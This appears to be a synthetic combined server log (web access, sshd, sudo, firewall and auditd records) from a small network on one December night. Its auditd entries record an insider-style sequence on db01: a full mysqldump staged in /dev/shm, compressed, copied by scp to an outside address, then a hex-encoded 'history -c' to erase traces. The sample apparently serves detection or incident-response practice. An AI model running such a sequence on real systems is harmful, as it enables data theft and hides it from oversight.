+10.20.3.12 - - [23/Dec/2026:21:25:59 +0530] "GET / HTTP/1.1" 304 9109 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.4.21 - - [23/Dec/2026:21:26:06 +0530] "GET /dashboard HTTP/1.1" 404 8961 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.4.37 - - [23/Dec/2026:21:28:25 +0530] "GET /api/v2/inventory?sku=AX-4471 HTTP/1.1" 404 4675 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.3.79 - - [23/Dec/2026:21:29:08 +0530] "POST /api/v2/session HTTP/1.1" 200 18636 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.4.83 - - [23/Dec/2026:21:29:13 +0530] "POST /api/v2/session HTTP/1.1" 304 14713 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.0.5 - - [23/Dec/2026:21:30:03 +0530] "GET /healthz HTTP/1.1" 200 17507 "-" "Prometheus/2.53.0"
+Dec 23 21:32:42 bastion01 sshd[13352]: Accepted publickey for rmehta from 10.20.9.15 port 55698 ssh2: ED25519 SHA256:dummy2969
+Dec 23 21:32:43 bastion01 sshd[13352]: pam_unix(sshd:session): session opened for user rmehta(uid=1001) by (uid=0)
+10.20.2.126 - - [23/Dec/2026:21:33:59 +0530] "GET / HTTP/1.1" 401 16167 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.0.5 - - [23/Dec/2026:21:35:03 +0530] "GET /healthz HTTP/1.1" 200 7316 "-" "Prometheus/2.53.0"
+Dec 23 21:37:05 app02 sshd[7684]: Accepted publickey for rmehta from 10.20.9.40 port 54670 ssh2: ED25519 SHA256:dummy8475
+Dec 23 21:37:06 app02 sshd[7684]: pam_unix(sshd:session): session opened for user rmehta(uid=1001) by (uid=0)
+10.20.0.5 - - [23/Dec/2026:21:40:03 +0530] "GET /healthz HTTP/1.1" 200 2243 "-" "Prometheus/2.53.0"
+Dec 23 21:41:37 bastion01 kernel: [55176.868531] [UFW BLOCK] IN=eth0 OUT= SRC=198.51.100.7 DST=10.20.0.11 PROTO=TCP SPT=45406 DPT=445
+10.20.0.5 - - [23/Dec/2026:21:45:03 +0530] "GET /healthz HTTP/1.1" 200 13329 "-" "Prometheus/2.53.0"
+Dec 23 21:46:05 app02 sshd[7684]: pam_unix(sshd:session): session closed for user rmehta
+10.20.0.5 - - [23/Dec/2026:21:50:03 +0530] "GET /healthz HTTP/1.1" 200 17024 "-" "Prometheus/2.53.0"
+Dec 23 21:50:23 db01 sudo: pnair : TTY=pts/0 ; PWD=/home/pnair ; USER=root ; COMMAND=/usr/bin/tail -n 100 /var/log/syslog
+10.20.2.33 - - [23/Dec/2026:21:50:56 +0530] "GET /api/v2/inventory?sku=AX-4471 HTTP/1.1" 200 17105 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+Dec 23 21:51:00 app02 sudo: pnair : TTY=pts/0 ; PWD=/home/pnair ; USER=root ; COMMAND=/usr/bin/journalctl -u app --since today
+10.20.2.244 - - [23/Dec/2026:21:51:20 +0530] "GET /assets/main.css HTTP/1.1" 200 16998 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+Dec 23 21:53:34 app02 sshd[10441]: Accepted publickey for pnair from 10.20.9.27 port 46386 ssh2: ED25519 SHA256:dummy5169
+Dec 23 21:53:35 app02 sshd[10441]: pam_unix(sshd:session): session opened for user pnair(uid=1003) by (uid=0)
+10.20.0.5 - - [23/Dec/2026:21:55:03 +0530] "GET /healthz HTTP/1.1" 200 15944 "-" "Prometheus/2.53.0"
+10.20.1.181 - - [23/Dec/2026:21:55:53 +0530] "POST /api/v2/session HTTP/1.1" 304 12032 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.4.199 - - [23/Dec/2026:21:57:10 +0530] "GET / HTTP/1.1" 200 13336 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+Dec 23 21:57:34 app02 sshd[10441]: pam_unix(sshd:session): session closed for user pnair
+Dec 23 21:57:42 bastion01 sshd[13352]: pam_unix(sshd:session): session closed for user rmehta
+10.20.0.5 - - [23/Dec/2026:22:00:03 +0530] "GET /healthz HTTP/1.1" 200 9019 "-" "Prometheus/2.53.0"
+10.20.2.41 - - [23/Dec/2026:22:00:55 +0530] "GET /api/v2/inventory?sku=AX-4471 HTTP/1.1" 201 13784 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.2.38 - - [23/Dec/2026:22:01:01 +0530] "GET /api/v2/inventory?sku=AX-4471 HTTP/1.1" 201 11012 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+Dec 23 22:01:33 web01 kernel: [71409.486250] [UFW BLOCK] IN=eth0 OUT= SRC=198.51.100.60 DST=10.20.0.11 PROTO=TCP SPT=56088 DPT=3389
+10.20.4.198 - - [23/Dec/2026:22:02:12 +0530] "GET /api/v2/inventory?sku=AX-4471 HTTP/1.1" 404 7371 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.1.67 - - [23/Dec/2026:22:02:21 +0530] "GET / HTTP/1.1" 200 574 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+Dec 23 22:03:53 db01 sudo: rmehta : TTY=pts/0 ; PWD=/home/rmehta ; USER=root ; COMMAND=/usr/bin/systemctl status nginx
+10.20.0.5 - - [23/Dec/2026:22:05:03 +0530] "GET /healthz HTTP/1.1" 200 15876 "-" "Prometheus/2.53.0"
+10.20.4.11 - - [23/Dec/2026:22:09:36 +0530] "GET /api/v2/orders?page=2 HTTP/1.1" 404 14328 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.0.5 - - [23/Dec/2026:22:10:03 +0530] "GET /healthz HTTP/1.1" 200 10389 "-" "Prometheus/2.53.0"
+10.20.4.130 - - [23/Dec/2026:22:10:43 +0530] "GET /dashboard HTTP/1.1" 304 18104 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.2.217 - - [23/Dec/2026:22:14:00 +0530] "POST /api/v2/session HTTP/1.1" 200 10822 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.0.5 - - [23/Dec/2026:22:15:03 +0530] "GET /healthz HTTP/1.1" 200 9228 "-" "Prometheus/2.53.0"
+10.20.4.178 - - [23/Dec/2026:22:16:23 +0530] "POST /api/v2/session HTTP/1.1" 404 14219 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+Dec 23 22:17:01 web01 CRON[29203]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+Dec 23 22:17:01 app02 CRON[21995]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+Dec 23 22:17:01 db01 CRON[21111]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+Dec 23 22:17:01 bastion01 CRON[23967]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+10.20.0.5 - - [23/Dec/2026:22:20:03 +0530] "GET /healthz HTTP/1.1" 200 19279 "-" "Prometheus/2.53.0"
+Dec 23 22:21:01 bastion01 sshd[4222]: Accepted publickey for deploy from 10.20.9.12 port 51167 ssh2: ED25519 SHA256:dummy9031
+Dec 23 22:21:02 bastion01 sshd[4222]: pam_unix(sshd:session): session opened for user deploy(uid=1010) by (uid=0)
+10.20.3.164 - - [23/Dec/2026:22:22:10 +0530] "GET /dashboard HTTP/1.1" 200 14023 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.2.127 - - [23/Dec/2026:22:24:43 +0530] "GET /assets/main.css HTTP/1.1" 304 13640 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.0.5 - - [23/Dec/2026:22:25:03 +0530] "GET /healthz HTTP/1.1" 200 16628 "-" "Prometheus/2.53.0"
+10.20.0.5 - - [23/Dec/2026:22:30:03 +0530] "GET /healthz HTTP/1.1" 200 8664 "-" "Prometheus/2.53.0"
+10.20.4.216 - - [23/Dec/2026:22:31:00 +0530] "GET / HTTP/1.1" 304 2644 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.2.67 - - [23/Dec/2026:22:31:13 +0530] "GET /api/v2/inventory?sku=AX-4471 HTTP/1.1" 200 12232 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.3.68 - - [23/Dec/2026:22:32:58 +0530] "POST /api/v2/session HTTP/1.1" 200 13526 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.0.5 - - [23/Dec/2026:22:35:03 +0530] "GET /healthz HTTP/1.1" 200 1612 "-" "Prometheus/2.53.0"
+Dec 23 22:38:01 bastion01 sshd[4222]: pam_unix(sshd:session): session closed for user deploy
+Dec 23 22:38:05 db01 sshd[28720]: Accepted publickey for deploy from 10.20.9.37 port 58458 ssh2: ED25519 SHA256:dummy3479
+Dec 23 22:38:06 db01 sshd[28720]: pam_unix(sshd:session): session opened for user deploy(uid=1010) by (uid=0)
+10.20.0.5 - - [23/Dec/2026:22:40:03 +0530] "GET /healthz HTTP/1.1" 200 3745 "-" "Prometheus/2.53.0"
+10.20.3.78 - - [23/Dec/2026:22:42:31 +0530] "GET /dashboard HTTP/1.1" 200 13313 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+Dec 23 22:44:28 bastion01 kernel: [58176.533859] [UFW BLOCK] IN=eth0 OUT= SRC=198.51.100.117 DST=10.20.0.11 PROTO=TCP SPT=46871 DPT=445
+10.20.0.5 - - [23/Dec/2026:22:45:03 +0530] "GET /healthz HTTP/1.1" 200 4488 "-" "Prometheus/2.53.0"
+10.20.0.5 - - [23/Dec/2026:22:50:03 +0530] "GET /healthz HTTP/1.1" 200 10705 "-" "Prometheus/2.53.0"
+10.20.2.217 - - [23/Dec/2026:22:52:10 +0530] "GET /assets/main.css HTTP/1.1" 200 17589 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.3.193 - - [23/Dec/2026:22:52:44 +0530] "GET /reports/monthly HTTP/1.1" 404 14330 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+Dec 23 22:52:58 bastion01 sshd[3056]: Accepted publickey for akumar from 10.20.9.31 port 44998 ssh2: ED25519 SHA256:dummy8105
+Dec 23 22:52:59 bastion01 sshd[3056]: pam_unix(sshd:session): session opened for user akumar(uid=1002) by (uid=0)
+Dec 23 22:54:05 db01 sshd[28720]: pam_unix(sshd:session): session closed for user deploy
+10.20.0.5 - - [23/Dec/2026:22:55:03 +0530] "GET /healthz HTTP/1.1" 200 9473 "-" "Prometheus/2.53.0"
+Dec 23 22:55:50 db01 kernel: [11663.212967] [UFW BLOCK] IN=eth0 OUT= SRC=198.51.100.87 DST=10.20.0.11 PROTO=TCP SPT=52828 DPT=23
+Dec 23 22:55:54 app02 sshd[10174]: Accepted publickey for deploy from 10.20.9.14 port 46953 ssh2: ED25519 SHA256:dummy4783
+Dec 23 22:55:55 app02 sshd[10174]: pam_unix(sshd:session): session opened for user deploy(uid=1010) by (uid=0)
+10.20.0.5 - - [23/Dec/2026:23:00:03 +0530] "GET /healthz HTTP/1.1" 200 14726 "-" "Prometheus/2.53.0"
+10.20.2.243 - - [23/Dec/2026:23:03:01 +0530] "POST /api/v2/session HTTP/1.1" 201 13588 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.0.5 - - [23/Dec/2026:23:05:03 +0530] "GET /healthz HTTP/1.1" 200 1938 "-" "Prometheus/2.53.0"
+10.20.1.87 - - [23/Dec/2026:23:05:03 +0530] "GET /api/v2/orders?page=2 HTTP/1.1" 401 5526 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.0.5 - - [23/Dec/2026:23:10:03 +0530] "GET /healthz HTTP/1.1" 200 12989 "-" "Prometheus/2.53.0"
+Dec 23 23:10:47 bastion01 sudo: rmehta : TTY=pts/0 ; PWD=/home/rmehta ; USER=root ; COMMAND=/usr/bin/journalctl -u app --since today
+10.20.2.183 - - [23/Dec/2026:23:11:31 +0530] "GET /api/v2/inventory?sku=AX-4471 HTTP/1.1" 200 3660 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+node=db01 type=SYSCALL msg=audit(1798047840.000:48010): arch=c000003e syscall=59 success=yes exit=0 ppid=28288 pid=28295 auid=1003 uid=1003 gid=1003 euid=1003 tty=(none) comm="mysqldump" exe="/usr/bin/mysqldump" key="exec"
+node=db01 type=EXECVE msg=audit(1798047840.000:48010): argc=4 a0="mysqldump" a1="--all-databases" a2="-r" a3="/dev/shm/q4.sql"
+Dec 23 23:14:37 db01 kernel: [80138.787629] [UFW BLOCK] IN=eth0 OUT= SRC=198.51.100.9 DST=10.20.0.11 PROTO=TCP SPT=38975 DPT=23
+node=db01 type=SYSCALL msg=audit(1798047890.000:48011): arch=c000003e syscall=59 success=yes exit=0 ppid=30671 pid=30678 auid=1003 uid=1003 gid=1003 euid=1003 tty=(none) comm="gzip" exe="/usr/bin/gzip" key="exec"
+node=db01 type=EXECVE msg=audit(1798047890.000:48011): argc=2 a0="gzip" a1="/dev/shm/q4.sql"
+10.20.0.5 - - [23/Dec/2026:23:15:03 +0530] "GET /healthz HTTP/1.1" 200 9753 "-" "Prometheus/2.53.0"
+Dec 23 23:15:39 web01 kernel: [73875.756525] [UFW BLOCK] IN=eth0 OUT= SRC=198.51.100.231 DST=10.20.0.11 PROTO=TCP SPT=56186 DPT=445
+node=db01 type=SYSCALL msg=audit(1798047940.000:48012): arch=c000003e syscall=59 success=yes exit=0 ppid=9284 pid=9291 auid=1003 uid=1003 gid=1003 euid=1003 tty=(none) comm="scp" exe="/usr/bin/scp" key="exec"
+node=db01 type=EXECVE msg=audit(1798047940.000:48012): argc=3 a0="scp" a1="/dev/shm/q4.sql.gz" a2="x@203.0.113.66:/tmp/"
+10.20.1.100 - - [23/Dec/2026:23:15:41 +0530] "GET /reports/monthly HTTP/1.1" 200 18850 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+node=db01 type=SYSCALL msg=audit(1798047990.000:48013): arch=c000003e syscall=59 success=yes exit=0 ppid=22521 pid=22528 auid=1003 uid=1003 gid=1003 euid=1003 tty=(none) comm="bash" exe="/usr/bin/bash" key="exec"
+node=db01 type=EXECVE msg=audit(1798047990.000:48013): argc=3 a0="bash" a1="-c" a2=686973746F7279202D63
+Dec 23 23:16:54 app02 sshd[10174]: pam_unix(sshd:session): session closed for user deploy
+Dec 23 23:16:58 bastion01 sshd[3056]: pam_unix(sshd:session): session closed for user akumar
+Dec 23 23:17:01 web01 CRON[18013]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+Dec 23 23:17:01 app02 CRON[8979]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+Dec 23 23:17:01 db01 CRON[31124]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+Dec 23 23:17:01 bastion01 CRON[3110]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+10.20.4.174 - - [23/Dec/2026:23:17:02 +0530] "POST /api/v2/session HTTP/1.1" 404 2496 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+Dec 23 23:18:25 bastion01 kernel: [38569.822476] [UFW BLOCK] IN=eth0 OUT= SRC=198.51.100.3 DST=10.20.0.11 PROTO=TCP SPT=52595 DPT=3389
+10.20.3.69 - - [23/Dec/2026:23:18:50 +0530] "POST /api/v2/session HTTP/1.1" 201 7412 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.2.104 - - [23/Dec/2026:23:19:01 +0530] "POST /api/v2/session HTTP/1.1" 401 11008 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.0.5 - - [23/Dec/2026:23:20:03 +0530] "GET /healthz HTTP/1.1" 200 18865 "-" "Prometheus/2.53.0"
+Dec 23 23:21:54 bastion01 sshd[27540]: Accepted publickey for akumar from 10.20.9.28 port 51489 ssh2: ED25519 SHA256:dummy3278
+Dec 23 23:21:55 bastion01 sshd[27540]: pam_unix(sshd:session): session opened for user akumar(uid=1002) by (uid=0)
+10.20.0.5 - - [23/Dec/2026:23:25:03 +0530] "GET /healthz HTTP/1.1" 200 17045 "-" "Prometheus/2.53.0"
+Dec 23 23:26:54 bastion01 sshd[27540]: pam_unix(sshd:session): session closed for user akumar
+Dec 23 23:27:22 db01 sshd[25618]: Accepted publickey for pnair from 10.20.9.38 port 51975 ssh2: ED25519 SHA256:dummy7926
+Dec 23 23:27:23 db01 sshd[25618]: pam_unix(sshd:session): session opened for user pnair(uid=1003) by (uid=0)
+10.20.0.5 - - [23/Dec/2026:23:30:03 +0530] "GET /healthz HTTP/1.1" 200 3052 "-" "Prometheus/2.53.0"
+Dec 23 23:34:32 bastion01 sshd[25394]: Accepted publickey for akumar from 10.20.9.22 port 50953 ssh2: ED25519 SHA256:dummy9783
+Dec 23 23:34:33 bastion01 sshd[25394]: pam_unix(sshd:session): session opened for user akumar(uid=1002) by (uid=0)
+10.20.0.5 - - [23/Dec/2026:23:35:03 +0530] "GET /healthz HTTP/1.1" 200 14747 "-" "Prometheus/2.53.0"
+Dec 23 23:37:22 db01 sshd[25618]: pam_unix(sshd:session): session closed for user pnair
+10.20.0.5 - - [23/Dec/2026:23:40:03 +0530] "GET /healthz HTTP/1.1" 200 964 "-" "Prometheus/2.53.0"
+Dec 23 23:43:13 bastion01 sshd[28646]: Accepted publickey for rmehta from 10.20.9.36 port 43163 ssh2: ED25519 SHA256:dummy6670
+Dec 23 23:43:14 bastion01 sshd[28646]: pam_unix(sshd:session): session opened for user rmehta(uid=1001) by (uid=0)
+10.20.0.5 - - [23/Dec/2026:23:45:03 +0530] "GET /healthz HTTP/1.1" 200 15733 "-" "Prometheus/2.53.0"
+10.20.2.86 - - [23/Dec/2026:23:47:31 +0530] "GET /assets/main.css HTTP/1.1" 200 14334 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.1.131 - - [23/Dec/2026:23:48:07 +0530] "GET /api/v2/inventory?sku=AX-4471 HTTP/1.1" 200 16324 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.2.131 - - [23/Dec/2026:23:49:06 +0530] "POST /api/v2/session HTTP/1.1" 200 13552 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.0.5 - - [23/Dec/2026:23:50:03 +0530] "GET /healthz HTTP/1.1" 200 4600 "-" "Prometheus/2.53.0"
+10.20.0.5 - - [23/Dec/2026:23:55:03 +0530] "GET /healthz HTTP/1.1" 200 8454 "-" "Prometheus/2.53.0"
+Dec 23 23:55:54 bastion01 sshd[11433]: Accepted publickey for akumar from 10.20.9.38 port 58625 ssh2: ED25519 SHA256:dummy8179
+Dec 23 23:55:55 bastion01 sshd[11433]: pam_unix(sshd:session): session opened for user akumar(uid=1002) by (uid=0)
+Dec 24 00:01:32 bastion01 sshd[25394]: pam_unix(sshd:session): session closed for user akumar
+Dec 24 00:05:54 bastion01 sshd[11433]: pam_unix(sshd:session): session closed for user akumar
+Dec 24 00:08:13 bastion01 sshd[28646]: pam_unix(sshd:session): session closed for user rmehta
